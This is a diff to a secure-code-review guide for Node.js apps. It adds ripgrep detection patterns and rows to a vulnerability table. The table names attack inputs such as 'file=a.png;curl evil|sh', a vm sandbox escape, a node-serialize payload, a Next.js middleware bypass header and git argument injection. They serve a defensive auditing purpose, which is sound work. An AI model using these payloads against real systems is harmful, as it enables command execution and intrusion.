@@ -31,13 +31,13 @@ rg -n "${JS[@]}" -e '\$where' -e '\.find(One|OneAndUpdate)?\(\s*req\.(body|query
   -e 'new RegExp\(' -e 'noent:\s*true' -e 'adm-zip|extractAllTo|unzipper|tar\.x\(' .
 
 # Weak randomness / timing / cookies
-rg -n "${JS[@]}" -e 'Math\.random\(' -e '(token|secret|signature|hmac|apiKey)\w*\s*(===?|!==?)\s' \
+rg -n "${JS[@]}" -e 'Math\.random\(' -e '(token|secret|signature|hmac|apiKey)\w*\s*(===?|!==?)\s*(req|request|ctx|body|headers?|params|query|input|provided|supplied|given|expected|stored|saved|actual|config|process|settings|this|user|record|row|\w*([Tt]oken|[Ss]ecret|[Ss]ignature|[Hh]mac|[Kk]ey|[Hh]ash|[Dd]igest|[Ss]ig))\b' \
   -e 'httpOnly:\s*false|secure:\s*false|sameSite:\s*.none' -e 'rejectUnauthorized:\s*false|NODE_TLS_REJECT_UNAUTHORIZED' .
 
 # Auth, JWT, CSRF, CORS, Next.js
 rg -n "${JS[@]}" -e 'jwt\.decode\(' -e 'jwt\.verify\(\s*[^,()]+,\s*[^,()]+\)' -e "'none'" \
   -e 'origin:\s*(true|\x27\*\x27|"\*")' -e 'credentials:\s*true' -e 'csurf' \
-  -e "Access-Control-Allow-Origin['\"],\s*[a-zA-Z_]\w*" -e "(?i)Access-Control-Allow-Credentials['\"],\s*['\"]?true" \
+  -e "(?i)Access-Control-Allow-Origin['\"],\s*[a-zA-Z_]\w*" -e "(?i)Access-Control-Allow-Credentials['\"],\s*['\"]?true" \
   -e "'use server'|\"use server\"" -e 'x-middleware-subrequest' -e 'NEXT_PUBLIC_' \
   -e 'dangerouslyAllowSVG|remotePatterns|hostname:\s*["\x27]\*\*' -e 'whitelist:\s*false|ValidationPipe\(\)' .
 # Route inventory (incl. sub-routers like invoiceRouter.get) for the authz pass
@@ -45,6 +45,17 @@ rg -n "${JS[@]}" -e '\b\w*([Rr]outer|app|server)\.(get|post|put|patch|delete|all
 rg -n -o --hidden -g '.env*' -e 'NEXT_PUBLIC_\w*(SECRET|KEY|TOKEN|PASSWORD|PRIVATE)' .   # report key names only, never values
 rg -n "${JS[@]}" 'ValidationPipe\(' . | rg -v 'whitelist'   # Nest: without whitelist/forbidNonWhitelisted extra DTO fields reach the ORM
 rg -n "${JS[@]}" -e '\.\.\.\s*(dto|body|input|data|req\.body)\b' -e 'introspection:\s*true|playground:\s*true|graphiql:\s*true' .   # spread into ORM writes; GraphQL dev surfaces
+# APPS WITHOUT EXPRESS (hand-rolled node:http, Fastify-like or custom routers). The lines above key on `req.`; these do not.
+rg -n "${JS[@]}" -e '\brouter\.(add|get|post|put|patch|delete)\(|createServer\(' -e '\.(add|register|handle|on)\(\s*["\x27](GET|POST|PUT|PATCH|DELETE)["\x27]' .   # route inventory for hand-written routers: every line is a row in the API inventory table
+rg -n "${JS[@]}" -e 'Object\.assign\(\s*[\w.\[\]]+\s*,\s*[^{\s)]' .   # mass assignment: is argument 2 the parsed request body (`Object.assign(project, parseJson(ctx.body))`)?
+rg -n "${JS[@]}" -e '\.(get|find\w*|load|fetch|read)\(\s*(String\(|Number\(|parseInt\()?\s*\w+(\.\w+)*\.(params|args)\b' .   # by-id lookups (`store.get(ctx.params.id)`): is the result checked against the caller's tenant or owner?
+rg -n -i "${JS[@]}" -e 'setHeader\(\s*["\x27](set-cookie|access-control-allow-origin)' -e 'samesite=none' .   # CORS and cookies set by hand, lower-case header names: reflected origin? cookie flags in the string?
+rg -n "${JS[@]}" -e '\bhttps?\.(get|request)\(\s*[^"\x27\s)]' -e '(^|[^.\w>])fetch\(\s*[^"\x27\s)]' -e 'require\(\s*["\x27](node:)?https?["\x27]\s*\)' .   # outbound request with a variable URL (SSRF); the require line finds files that call Node core http through an alias
+rg -n "${JS[@]}" -e 'new Function\(|\bvm\.(run|Script|compile)|child_process|(^|[^.\w])spawn(Sync)?\(|execSync\(' .   # code and command execution wherever it sits (plugin loaders, MCP transports, tool runners)
+rg -n "${JS[@]}" -e 'new RegExp\(\s*[^"\x27/\s)]' .   # a regular expression built from a variable: request input here is ReDoS and regex injection
+rg -n "${JS[@]}" -e 'for\s*\(\s*(const|let|var)\s+\w+\s+in\b' .   # hand-written recursive copy or merge: does it skip __proto__, constructor and prototype, and who supplies the source object?
+rg -n "${JS[@]}" -g '*tool*' -g '**/tools/**' -g '*workspace*' -g '*upload*' -g '*file*' -g '*patch*' -g '*artifact*' -e 'path\.(join|resolve)\(' .   # paths built in tool, workspace and file helpers: is the result checked to stay under the root AFTER resolving?
+rg -n "${JS[@]}" -e '\benv\s*:\s*(\{\s*\.\.\.process\.env|process\.env\b)|\b(PATH|HOME|cwd)\s*:\s*[^"\x27\s]' -e '(exec(File)?(Sync)?|spawn(Sync)?)\(\s*["\x27](git|npm|npx|pnpm|yarn|curl|tar|ssh|wget|docker)["\x27]' .   # child process environment and search path (CWE-426/427), and commands whose user-chosen arguments could start with a dash (CWE-88)
 ```
 
 Grep misses hand-written helpers: also read any recursive merge/clone/`set(path)` helper in `utils/`/`lib/`, and every SQL builder that joins strings.
@@ -55,6 +66,7 @@ Grep misses hand-written helpers: also read any recursive merge/clone/`set(path)
 |---|---|---|---|
 | `eval`, `new Function`, `setTimeout(string)`, `vm.run*`, `vm2` | Code injection (CWE-94/95) | Sends `require('child_process').execSync('id')`; `vm` is not a sandbox (`this.constructor.constructor('return process')()`); `vm2` is discontinued with known escapes | Remove; use a parser/lookup table; for untrusted code, an isolated process/container (or `isolated-vm`), not `vm`/`vm2` |
 | `child_process.exec/execSync`, `spawn/execFile(...,{shell:true})` | OS command injection (CWE-78) | `file=a.png;curl evil\|sh` | `execFile`/`spawn` with args array, no shell; validate; `--` before user args if the tool honors it, else reject leading `-` (CWE-88) |
+| `execFile`/`spawn` options: `env: {...process.env}`, `PATH`/`HOME`/`cwd` set to a workspace or upload folder; argv values chosen by a user or a model | Untrusted search path (CWE-426/427), secrets handed to the child, argument injection (CWE-88) | Drops a file named `npm` or `git`, a `.npmrc` or a `.gitconfig` into the folder the command runs in, and the tool runs it or obeys it; passes `--upload-pack=...` or `-o ...` as a "branch name"; a build script prints the inherited API keys | Absolute binary path or a `PATH` of fixed system directories; `HOME` and `cwd` outside anything users, agents or repositories can write (or a throwaway empty directory); an explicit minimal `env`; `--` before operands and reject values starting with `-` (fix-playbooks-code.md §3) |
 | `node-serialize.unserialize`, `js-yaml` <4 `load`, `serialize-javascript` output eval'd | Deserialization (CWE-502) | IIFE `_$$ND_FUNC$$_function(){...}()` runs on parse | `JSON.parse` + schema (zod/ajv/valibot); js-yaml 4 `load` (safe schema) |
 | React Server Functions (`react-server-dom-*` 19.0.0–19.2.0) | Deserialization RCE, CVE-2025-55182 "React2Shell" (CWE-502) | Unauthenticated crafted Flight payload to any Server Function endpoint gives RCE | Upgrade `react-server-dom-*` to 19.0.1/19.1.2/19.2.1+ and patched Next.js 15/16 (verify current advisory; follow-up CVEs needed later patches) |
 | Next.js middleware-only auth | Auth bypass, CVE-2025-29927 (CWE-285/863) | Sends `x-middleware-subrequest: middleware` (value varies by version) so middleware is skipped on self-hosted `next start` | Upgrade (12.3.5/13.5.9/14.2.25/15.2.3+, verify current advisory); strip the header at the edge; re-check auth in route handlers, Server Actions, and data layer |
